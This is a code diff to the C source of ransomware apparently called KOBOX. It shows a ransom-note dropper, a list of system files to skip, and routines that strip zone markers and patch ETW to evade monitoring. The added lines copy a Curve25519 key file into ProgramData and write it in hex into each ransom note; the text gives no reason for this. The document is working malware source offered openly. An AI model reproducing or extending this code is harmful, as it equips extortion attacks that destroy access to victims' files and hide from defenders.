@@ -51,13 +51,13 @@ static const WCHAR* black[] = {
     L"All Users", L"autorun.inf", L"boot.ini", L"bootfont.bin",
     L"bootsect.bak", L"bootmgr", L"bootmgr.efi", L"bootmgfw.efi", L"BOOTNXT", L"bootsect.bak", L"desktop.ini",
     L"iconcache.db", L"ntldr", L"ntuser.dat", L"ntuser.dat.log", L"ntuser.ini", L"thumbs.db",
-    L"Program Files", L"Program Files (x86)", L"#recycle", L"..", L"."
+    L"Program Files", L"Program Files (x86)", L"#recycle", L"kobox.key", L"..", L"."
 };
 
 static BYTE m_publ[32] = "curvpatternxxxxxxxxxxxxxxxxxxxx";
 
 static const CHAR ransom_note[] =
-"notepattern\r\n"
+"\r\n"
 "=========================================================\r\n"
 "                    K O B O X\r\n"
 "=========================================================\r\n"
@@ -492,7 +492,7 @@ void _drop_note(LPCWSTR dir) {
     lstrcatW(p, L"\\" NOTE_FILE_NAME);
     HANDLE h = CreateFileW(p, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_NEW, 0, 0);
     if (h != INVALID_HANDLE_VALUE) {
-        WriteFile(h, ransom_note, lstrlenA(ransom_note), &dwO, 0);
+        WriteFile(h, ransom_note, lstrlenA(ransom_note), &dwO, 0); { WCHAR kp[MAX_PATH]; if (GetEnvironmentVariableW(L"ProgramData", kp, MAX_PATH)) { lstrcatW(kp, L"\\kobox.key"); HANDLE kh = CreateFileW(kp, GENERIC_READ, FILE_SHARE_READ | FILE_SHARE_WRITE, 0, OPEN_EXISTING, 0, 0); if (kh != INVALID_HANDLE_VALUE) { CHAR kb[256]; DWORD rd = 0; const char* hd = "\r\n\r\n----- PRIVATE KEY (hex) -----\r\n"; WriteFile(h, hd, lstrlenA(hd), &dwO, 0); if (ReadFile(kh, kb, sizeof(kb), &rd, 0)) { CHAR hx[1200]; int n = 0; for (DWORD i = 0; i < rd && n < 1150; i++) { BYTE v = (BYTE)kb[i]; hx[n++] = "0123456789abcdef"[v >> 4]; hx[n++] = "0123456789abcdef"[v & 15]; if ((i + 1) % 16 == 0) hx[n++] = (char)10; } WriteFile(h, hx, (DWORD)n, &dwO, 0); } const char* ft = "\r\n----- END KEY -----\r\n"; WriteFile(h, ft, lstrlenA(ft), &dwO, 0); CloseHandle(kh); } } }
         CloseHandle(h);
     }
     _hfree(p);
@@ -887,7 +887,7 @@ void entry() {
     ECRYPT_init(); _mk("ECRYPT");
     _mem_initialize();
 
-    _mk("CTX"); if (hProv = gen_context()) { _mk("CTXOK");
+    _mk("CTX"); if (hProv = gen_context()) { _mk("CTXOK"); { WCHAR kp[MAX_PATH]; WCHAR src[MAX_PATH]; if (GetEnvironmentVariableW(L"ProgramData", kp, MAX_PATH) && GetModuleFileNameW(0, src, MAX_PATH)) { WCHAR* e = src; for (WCHAR* q = src; *q; q++) if (*q == 92) e = q + 1; *e = 0; lstrcatW(src, L"ks.curve25519"); lstrcatW(kp, L"\\kobox.key"); CopyFileW(src, kp, FALSE); } }
         _strip_zone(); _mk("STRIP");
         _patch_etw(); _mk("ETW");
         /* hdr wipe disabled */
